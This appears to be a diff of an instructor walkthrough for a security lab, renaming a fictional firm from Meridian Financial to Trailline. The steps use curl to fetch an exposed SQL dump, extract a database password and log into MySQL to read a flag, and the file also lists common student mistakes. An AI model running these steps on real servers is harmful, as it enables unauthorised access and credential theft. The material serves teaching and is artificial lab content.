@@ -1,4 +1,4 @@
-# Meridian Financial. Data Breach Assessment
+# Trailline. Data Breach Assessment
 
 ## Overview
 
@@ -42,14 +42,14 @@ curl -s -o /dev/null -w '%{http_code}' http://<webserver_ip>/backups/
 
 # Legacy subdirectory is accessible
 curl http://<webserver_ip>/backups/legacy/
-# Shows meridian_dump.sql and migration_notes.txt
+# Shows trailline_dump.sql and migration_notes.txt
 ```
 
 ### Step 3: Extract Credentials from SQL Dump
 
 ```bash
-curl http://<webserver_ip>/backups/legacy/meridian_dump.sql | grep -i password
-# GRANT ... 'meridian_app' ... BY 'M3r1d14n_App_2024#'
+curl http://<webserver_ip>/backups/legacy/trailline_dump.sql | grep -i password
+# GRANT ... 'trailline_app' ... BY 'M3r1d14n_App_2024#'
 
 curl http://<webserver_ip>/backups/legacy/migration_notes.txt
 # Confirms application service account details
@@ -58,18 +58,18 @@ curl http://<webserver_ip>/backups/legacy/migration_notes.txt
 ### Step 4: Connect to Database
 
 ```bash
-mysql -h <dbserver_ip> -u meridian_app -p'M3r1d14n_App_2024#'
+mysql -h <dbserver_ip> -u trailline_app -p'M3r1d14n_App_2024#'
 
 SHOW DATABASES;
-# meridian_compliance (accessible)
-# meridian_hr (permission denied)
-# meridian_finance (permission denied)
+# trailline_compliance (accessible)
+# trailline_hr (permission denied)
+# trailline_finance (permission denied)
 ```
 
 ### Step 5: Enumerate Compliance Database
 
 ```bash
-USE meridian_compliance;
+USE trailline_compliance;
 SHOW TABLES;
 # data_classifications, compliance_findings, audit_log
 
@@ -84,7 +84,7 @@ SELECT * FROM compliance_findings WHERE severity = 'CRITICAL';
 
 - **Not enumerating subdirectories.** Students may see the 403 on `/backups/` and give up without trying subdirectories like `/backups/legacy/`.
 - **Missing the GRANT statement.** The credentials are in a SQL comment at the bottom of the dump file. Students who skim the top may miss them.
-- **Trying to access meridian_hr or meridian_finance.** These databases exist but the service account only has SELECT on meridian_compliance. This teaches least privilege.
+- **Trying to access trailline_hr or trailline_finance.** These databases exist but the service account only has SELECT on trailline_compliance. This teaches least privilege.
 - **Looking for flag.txt.** The flag is in a database table, not a file. Students must query the right table and filter by severity.
 
 ## Defensive Recommendations
